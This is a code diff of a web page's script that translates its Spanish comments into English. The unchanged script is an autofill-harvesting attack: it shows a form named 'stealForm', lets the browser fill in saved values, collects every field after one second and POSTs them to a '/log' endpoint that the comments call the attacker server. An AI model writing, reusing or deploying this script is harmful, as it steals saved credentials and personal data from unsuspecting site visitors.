@@ -13,8 +13,8 @@
 
   <script>
     window.onload = function() {
-      // Forzar que el navegador rellene el formulario
-      document.getElementById('stealForm').style.display = 'block'; // Mostrar para que autocomplete funcione en algunos navegadores
+      // Force the browser to autofill the form
+      document.getElementById('stealForm').style.display = 'block'; // Show so autocomplete works in some browsers
       setTimeout(() => {
         const form = document.getElementById('stealForm');
         // Leer los valores autocompletados
@@ -22,13 +22,13 @@
         for (let element of form.elements) {
           data[element.name] = element.value;
         }
-        // Enviar datos robados al servidor atacante
+        // Send the harvested data to the attacker server
         fetch('/log', {
           method: 'POST',
           headers: {'Content-Type': 'application/json'},
           body: JSON.stringify(data)
         });
-      }, 1000); // Esperar 1 segundo para que autocomplete rellene
+      }, 1000); // Wait one second so autocomplete can fill the fields
     }
   </script>
 </body>
